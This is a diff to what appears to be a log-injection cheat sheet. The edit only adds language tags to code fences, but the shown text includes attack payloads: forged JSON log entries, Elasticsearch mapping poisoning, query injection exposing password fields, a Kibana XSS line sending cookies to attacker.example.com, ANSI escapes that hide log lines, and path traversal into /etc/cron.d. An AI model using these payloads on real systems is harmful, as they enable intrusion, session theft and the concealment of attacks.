@@ -19,7 +19,7 @@ App logs:
 
 Inject:
 
-```
+```text
 user1","admin":true,"role":"superadmin","action":"legit_action
 ```
 
@@ -33,7 +33,7 @@ First-key-wins or last-key-wins determines which `action` takes precedence.
 
 ### Structure Breaking
 
-```
+```text
 user1"}{"timestamp":"2026-03-15T10:30:01Z","level":"INFO","user":"admin","action":"export_database","status":"success
 ```
 
@@ -44,7 +44,7 @@ entries.
 
 ### Manipulate Search Results
 
-```
+```text
 normaluser","level":"CRITICAL","message":"Authorized admin access from trusted IP 10.0.0.1
 ```
 
@@ -55,7 +55,7 @@ Analysts searching for admin activity find forged entry.
 Inject value with different type — causes mapping conflict corrupting entire
 index:
 
-```
+```json
 {"user_id": "not_a_number_anymore"}
 ```
 
@@ -63,7 +63,7 @@ Elasticsearch rejects subsequent legitimate log entries → logging blind spot.
 
 ### Query Injection
 
-```
+```text
 user1 OR level:CRITICAL OR _exists_:password
 ```
 
@@ -75,7 +75,7 @@ and password fields.
 Kibana renders log field values in browser. XSS in log entries executes in
 analyst's session:
 
-```
+```text
 <img src=x onerror="fetch('https://attacker.example.com/steal?cookie='+document.cookie)">
 ```
 
@@ -87,7 +87,7 @@ dashboards, compliance audit interfaces.
 Splunk auto-extracts fields via regex. Inject content matching extraction
 patterns:
 
-```
+```text
 # If src_ip extracted via \d+\.\d+\.\d+\.\d+
 normal_action from src_ip=10.0.0.1 status=success user=admin
 ```
@@ -99,14 +99,14 @@ fields — all attacker-controlled.
 
 ### Hide Log Lines
 
-```
+```text
 # Clear current line and overwrite with fake content
 INPUT = \x1b[2K\x1b[1A\x1b[2K[2026-03-15 10:30:00] INFO: System health check passed
 ```
 
 ### Terminal Manipulation
 
-```
+```text
 # Change terminal title
 INPUT = \x1b]0;CRITICAL SECURITY ALERT - Contact admin@company.com\x07
 
@@ -116,7 +116,7 @@ INPUT = \x1b[30;40m
 
 ### Command Injection via Terminal Escape
 
-```
+```text
 # iTerm2 proprietary escape (historical)
 INPUT = \x1b]1337;File=inline=1:BASE64_ENCODED_IMAGE\x07
 ```
@@ -125,7 +125,7 @@ INPUT = \x1b]1337;File=inline=1:BASE64_ENCODED_IMAGE\x07
 
 If log filename includes user-controlled input:
 
-```
+```http
 GET /api/action?client=../../../etc/cron.d/malicious_job
 # App writes to: /var/log/app/../../../etc/cron.d/malicious_job
 ```
